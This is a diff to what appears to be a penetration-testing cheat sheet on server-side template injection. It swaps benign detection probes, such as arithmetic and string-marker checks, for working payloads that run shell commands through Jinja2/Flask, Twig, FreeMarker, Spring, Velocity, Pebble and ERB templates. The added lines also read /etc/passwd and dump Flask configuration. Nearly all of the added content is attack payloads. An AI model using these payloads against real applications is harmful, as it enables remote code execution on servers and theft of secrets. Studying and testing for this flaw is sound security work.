@@ -37,37 +37,65 @@ Server-Side Template Injection occurs when input is compiled as template source 
 
 <details open>
 
-<summary>Evaluation Controls</summary>
+<summary>Detection</summary>
 
-Submit probes separately and compare with literal text. A rendered number is evidence only when the response changes in a way consistent with template evaluation.
-
-{% code title="Jinja or Twig arithmetic candidate" overflow="wrap" %}
+{% code title="Jinja2 / Twig / Pebble — expect 49" overflow="wrap" %}
 ```text
-{{ 6 * 8 }}
+{{7*7}}
 ```
 {% endcode %}
 
-{% code title="FreeMarker expression candidate" overflow="wrap" %}
+{% code title="FreeMarker / Mako — expect 49" overflow="wrap" %}
 ```text
-${6 * 8}
+${7*7}
 ```
 {% endcode %}
 
-{% code title="ERB expression candidate" overflow="wrap" %}
+{% code title="ERB (Ruby) — expect 49" overflow="wrap" %}
 ```text
-<%= 6 * 8 %>
+<%= 7*7 %>
 ```
 {% endcode %}
 
-{% code title="Velocity expression candidate" overflow="wrap" %}
+{% code title="Generic expression test" overflow="wrap" %}
 ```text
-#set($probe = 6 * 8)$probe
+#{7*7}
 ```
 {% endcode %}
 
-{% code title="Plain-text control" overflow="wrap" %}
+{% code title="Velocity — expect 49" overflow="wrap" %}
 ```text
-SSTI_MARKER_6_times_8
+#set($x=7*7)$x
+```
+{% endcode %}
+
+{% code title="Jinja2 vs Twig (Jinja2: 7777777, Twig: 49)" overflow="wrap" %}
+```text
+{{7*'7'}}
+```
+{% endcode %}
+
+{% code title="Twig — dump application object" overflow="wrap" %}
+```text
+{{dump(app)}}
+```
+{% endcode %}
+
+{% code title="Jinja2/Flask — dump config" overflow="wrap" %}
+```text
+{{config}}
+```
+{% endcode %}
+
+{% code title="Spring Expression Language (SpEL)" overflow="wrap" %}
+```text
+${T(java.lang.Runtime)}
+```
+{% endcode %}
+
+{% code title="Thymeleaf — expect 49" overflow="wrap" %}
+```text
+*{7*7}
 ```
 {% endcode %}
 
@@ -75,119 +103,138 @@ SSTI_MARKER_6_times_8
 
 <details open>
 
-<summary>Jinja Context</summary>
+<summary>Jinja2 / Flask RCE</summary>
 
-These expressions require Jinja rendering. Attribute availability depends on the objects exposed by the application and sandbox policy.
-
-{% code title="Use a string method through Jinja" overflow="wrap" %}
+{% code title="RCE via config globals" overflow="wrap" %}
 ```text
-{{ 'ssti_marker'.upper() }}
+{{config.__class__.__init__.__globals__['os'].popen('id').read()}}
 ```
 {% endcode %}
 
-{% code title="Calculate a list length" overflow="wrap" %}
+{% code title="List all subclasses" overflow="wrap" %}
 ```text
-{{ [2, 4, 8] | length }}
+{{''.__class__.__mro__[1].__subclasses__()}}
 ```
 {% endcode %}
 
-{% code title="Differentiate multiplication semantics" overflow="wrap" %}
+{% code title="Popen via subclass index X" overflow="wrap" %}
 ```text
-{{ 6 * '8' }}
+{{''.__class__.__mro__[1].__subclasses__()[X]('id',shell=True,stdout=-1).communicate()}}
 ```
 {% endcode %}
 
-Jinja repeats the string; other engines may coerce values or reject the expression.
-
-{% code title="Read a Flask configuration value" overflow="wrap" %}
+{% code title="RCE via request object" overflow="wrap" %}
 ```text
-{{ config.get('DEBUG') }}
+{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}
 ```
 {% endcode %}
 
-Flask commonly exposes config in its template context; plain Jinja does not automatically do so.
-
-{% code title="Observe the class of an exposed object" overflow="wrap" %}
+{% code title="RCE via cycler object" overflow="wrap" %}
 ```text
-{{ config.__class__.__name__ }}
+{{cycler.__init__.__globals__.os.popen('id').read()}}
 ```
 {% endcode %}
 
-Requires config to exist and attribute access to be permitted. Sandboxed environments may reject double-underscore attributes.
+{% code title="RCE via lipsum" overflow="wrap" %}
+```text
+{{lipsum.__globals__.os.popen('id').read()}}
+```
+{% endcode %}
 
 </details>
 
 <details open>
 
-<summary>Twig & FreeMarker</summary>
+<summary>Twig RCE</summary>
 
-Shared delimiters do not identify an engine. Compare results from distinct filters or built-ins.
-
-{% code title="Twig upper filter" overflow="wrap" %}
+{% code title="RCE via filter function" overflow="wrap" %}
 ```text
-{{ 'ssti_marker'|upper }}
+{{['id']|filter('system')}}
 ```
 {% endcode %}
 
-{% code title="Twig array length" overflow="wrap" %}
+{% code title="RCE via map function" overflow="wrap" %}
 ```text
-{{ [2, 4, 8]|length }}
+{{['id']|map('system')}}
 ```
 {% endcode %}
 
-{% code title="FreeMarker string built-in" overflow="wrap" %}
+{% code title="Twig &lt; 1.20 registerCallback RCE" overflow="wrap" %}
 ```text
-${"ssti_marker"?upper_case}
+{{_self.env.registerUndefinedFilterCallback('exec')}}{{_self.env.getFilter('id')}}
 ```
 {% endcode %}
 
-{% code title="FreeMarker numeric formatting" overflow="wrap" %}
+{% code title="Direct string filter RCE" overflow="wrap" %}
 ```text
-${(6 * 8)?c}
+{{'id'|filter('system')}}
 ```
 {% endcode %}
-
-{% code title="FreeMarker version value" overflow="wrap" %}
-```text
-${.version}
-```
-{% endcode %}
-
-This special variable is FreeMarker-specific; a literal response suggests the expression was not rendered.
 
 </details>
 
 <details open>
 
-<summary>Ruby & Java Template Syntax</summary>
+<summary>FreeMarker / Velocity / Java</summary>
 
-Expressions execute with the features supplied by their template engine, not by the delimiter alone.
-
-{% code title="ERB string transformation" overflow="wrap" %}
+{% code title="FreeMarker" overflow="wrap" %}
 ```text
-<%= "ssti_marker".upcase %>
+<#assign ex="freemarker.template.utility.Execute"?new()>${ex("id")}
 ```
 {% endcode %}
 
-{% code title="ERB bounded range rendering" overflow="wrap" %}
+{% code title="Spring" overflow="wrap" %}
 ```text
-<%= (1..3).to_a.join("-") %>
+${T(java.lang.Runtime).getRuntime().exec("id")}
 ```
 {% endcode %}
 
-{% code title="Velocity variable assignment" overflow="wrap" %}
+{% code title="Velocity" overflow="wrap" %}
 ```text
-#set($probe = "SSTI_MARKER")$probe
+#set($rt=$x.class.forName("java.lang.Runtime"))#set($ex=$rt.getRuntime().exec("id"))
 ```
 {% endcode %}
 
-{% code title="Thymeleaf text inlining" overflow="wrap" %}
+{% code title="Pebble" overflow="wrap" %}
 ```text
-[[${6 * 8}]]
+${product.getClass().forName("java.lang.Runtime").getRuntime().exec("id")}
 ```
 {% endcode %}
-
-Requires Thymeleaf text inlining and an expression-enabled context; this is not general JSP syntax.
 
 </details>
 
+<details open>
+
+<summary>ERB / Ruby</summary>
+
+{% code title="Backtick command execution" overflow="wrap" %}
+```text
+<%= `id` %>
+```
+{% endcode %}
+
+{% code title="System call" overflow="wrap" %}
+```text
+<%= system("id") %>
+```
+{% endcode %}
+
+{% code title="IO.popen execution" overflow="wrap" %}
+```text
+<%= IO.popen("id").read %>
+```
+{% endcode %}
+
+{% code title="Read file" overflow="wrap" %}
+```text
+<%= File.read("/etc/passwd") %>
+```
+{% endcode %}
+
+{% code title="List directory" overflow="wrap" %}
+```text
+<%= Dir.entries("/") %>
+```
+{% endcode %}
+
+</details>
